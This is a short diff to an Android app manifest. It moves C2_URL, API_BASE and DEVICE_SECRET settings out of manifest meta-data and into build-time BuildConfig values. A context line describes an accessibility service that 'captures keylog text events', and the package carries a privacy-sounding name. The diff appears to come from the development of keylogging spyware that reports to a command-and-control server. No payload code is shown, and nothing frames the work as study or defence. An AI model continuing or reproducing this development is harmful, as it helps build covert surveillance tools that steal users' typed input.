@@ -42,15 +42,9 @@
             </intent-filter>
         </activity>
 
-        <meta-data
-            android:name="com.anon.privacy.C2_URL"
-            android:value="${C2_URL}" />
-        <meta-data
-            android:name="com.anon.privacy.API_BASE"
-            android:value="${API_BASE}" />
-        <meta-data
-            android:name="com.anon.privacy.DEVICE_SECRET"
-            android:value="${DEVICE_SECRET}" />
+        <!-- Build config values (C2_URL, API_BASE, DEVICE_SECRET) are injected
+             at build time via BuildConfig (see app/build.gradle.kts). They are
+             read from BuildConfig at runtime, not from manifest meta-data. -->
 
         <!-- Accessibility service — captures keylog text events -->
         <service
